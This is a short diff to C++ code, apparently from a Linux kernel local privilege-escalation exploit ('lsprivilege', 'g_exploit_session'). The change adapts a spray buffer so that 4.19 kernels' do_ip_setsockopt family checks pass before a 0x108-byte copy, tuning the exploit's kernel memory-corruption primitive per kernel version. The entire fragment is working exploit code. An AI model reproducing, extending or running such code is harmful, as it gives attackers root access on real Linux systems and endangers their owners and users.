@@ -69,8 +69,16 @@ namespace lsprivilege::route {
                        static_cast<size_t>(*layout.lock_offset), stamp_size);
             return status;
         }
-        uint16_t family = AF_UNSPEC;
+        const profile::kernel_offsets *values =
+                session::g_exploit_session.profile.values();
+        const bool legacy419 = values && values->meta.kernel_major == 4;
+        /* 4.19 do_ip_setsockopt validates both gsr_group.ss_family (+8) and
+         * gsr_source.ss_family (+0x88) == AF_INET before the 0x108-byte copy. */
+        uint16_t family = legacy419 ? AF_INET : AF_UNSPEC;
         memcpy(stamp + 8, &family, sizeof(family));
+        if (legacy419 && stamp_size >= 0x8a) {
+            memcpy(stamp + 0x88, &family, sizeof(family));
+        }
 
         int32_t fd = socket(AF_INET, SOCK_DGRAM | SOCK_CLOEXEC, 0);
         if (fd < 0) {
